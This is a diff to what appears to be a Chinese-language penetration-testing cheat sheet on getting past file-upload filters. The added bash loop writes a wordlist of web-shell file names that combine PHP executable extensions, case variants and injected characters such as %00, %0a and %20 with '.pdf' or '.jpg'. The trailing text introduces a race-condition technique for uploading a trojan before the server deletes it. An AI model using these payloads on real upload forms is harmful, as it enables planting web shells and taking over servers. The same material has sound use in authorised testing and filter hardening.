@@ -47,6 +47,15 @@ for char in '%20' '%0a' '%00' '%0d0a' '/' '.\\' '.' '…' ':'; do
         echo "shell.jpg$ext$char" >> wordlist.txt
     done
 done
+
+for char in '%20' '%0a' '%00' '%0d0a' '/' '.\\' '.' '…' ':'; do
+    for ext in '.php' '.phar' '.phtml' '.pht' '.phpt' '.phtm' '.phps' '.phP' '.Php' '.PHp' '.pHP' '.pgif' '.php3' '.php4' '.php5' '.php7' '.php8' '.inc'; do
+        echo "shell$char$ext.pdf" >> wordlist.txt
+        echo "shell$ext$char.pdf" >> wordlist.txt
+        echo "shell.pdf$char$ext" >> wordlist.txt
+        echo "shell.pdf$ext$char" >> wordlist.txt
+    done
+done
 ```
 ### 条件竞争绕过
 服务器对文件进行检测，如果不符合则删除文件，这其中需要一些时间，我们可以利用这个时间差进行上传木马，要求服务器接收到文件不会重命名。
